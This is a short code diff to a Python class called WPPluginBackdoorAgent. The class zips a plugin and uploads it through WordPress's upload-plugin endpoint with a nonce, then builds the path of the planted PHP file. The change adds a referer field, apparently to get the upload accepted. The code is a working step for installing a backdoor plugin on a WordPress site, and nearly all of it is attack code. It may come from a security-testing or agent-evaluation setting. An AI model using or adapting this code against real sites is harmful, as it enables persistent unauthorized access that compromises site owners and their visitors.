@@ -30,7 +30,7 @@ class WPPluginBackdoorAgent(Agent):
             z.close()
             zbytes = buf.getvalue()
             rr = http.request(base + "/wp-admin/update.php?action=upload-plugin", "POST",
-                              data={"_wpnonce": nonce, "install-plugin-submit": "Install Now"},
+                              data={"_wpnonce": nonce, "_wp_http_referer": "/wp-admin/plugin-install.php?tab=upload", "install-plugin-submit": "Install Now"},
                               files={"pluginzip": (slug + ".zip", zbytes, "application/zip")},
                               timeout=30, allow_redirects=True)
             full = base + "/wp-content/plugins/" + slug + "/" + slug + ".php"
